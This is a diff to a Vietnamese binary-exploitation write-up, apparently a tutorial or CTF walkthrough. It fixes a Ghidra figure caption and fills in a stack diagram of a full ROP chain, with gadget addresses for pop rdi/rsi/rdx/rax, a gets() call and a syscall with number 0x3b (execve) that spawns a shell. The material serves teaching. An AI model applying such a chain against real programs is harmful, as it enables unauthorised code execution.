@@ -227,7 +227,7 @@ Phần này chúng tôi sẽ hiểu chương trình có gì và sẽ hoạt đ�
     </kbd>
 </p>
 <p align="center">
-   <strong>Hình 4.1 – Phân tích ngược với công cụ Ghidra.</strong>
+   <strong>Hình 4.1: Phân tích ngược với công cụ Ghidra.</strong>
 </p>
 
 
@@ -393,10 +393,34 @@ Khi đã tìm xong các địa chỉ/Gadget cần thiết, điều quan trọng 
           Địa chỉ cao
           (0xFFFFFFFF)
 
-
-|    Gadget 1     | ---> | 
+._________________.      .__________.
+|    Gadget 13    | ---> | 0x40132e | <- Syscall
+|_________________|      |__________|
+|    Gadget 12    | ---> | BBBBBBBB | <- Padding 0x28 'B'
+|_________________|      |__________|
+|    Gadget 11    | ---> | 0x000000 | <- Tham số 0
+|_________________|      |__________|
+|    Gadget 10    | ---> | 0x4043e4 | <- POP Rdx
+|_________________|      |__________|
+|    Gadget 9     | ---> | 0x000000 | <- Tham số 0
+|_________________|      |__________|
+|    Gadget 8     | ---> | 0x4015ae | <- POP Rsi
+|_________________|      |__________|
+|    Gadget 7     | ---> | 0x406c80 | <- read write section
+|_________________|      |__________|
+|    Gadget 6     | ---> | 0x40220e | <- POP Rdi
+|_________________|      |__________|
+|    Gadget 5     | ---> |   0x3b   | <- Syscall number
+|_________________|      |__________|
+|    Gadget 4     | ---> | 0x401001 | <- POP rax
+|_________________|      |__________|
+|    Gadget 3     | ---> | 0x401510 | <- Gets() symbol
+|_________________|      |__________|
+|    Gadget 2     | ---> | 0x406c80 | <- read write section
+|_________________|      |__________|
+|    Gadget 1     | ---> | 0x40220e | <- POP Rdi
 |-----------------|      |----------|
-| return address  | ---> | 0x401510 | <- gets() symbol
+| return address  | ---> | 0x401002 | <- Ret, stack alignment
 |                 |      |          |
 |-----------------|      |----------|  __
 |   saved RBP     | ---> | AAAAAAAA |    \
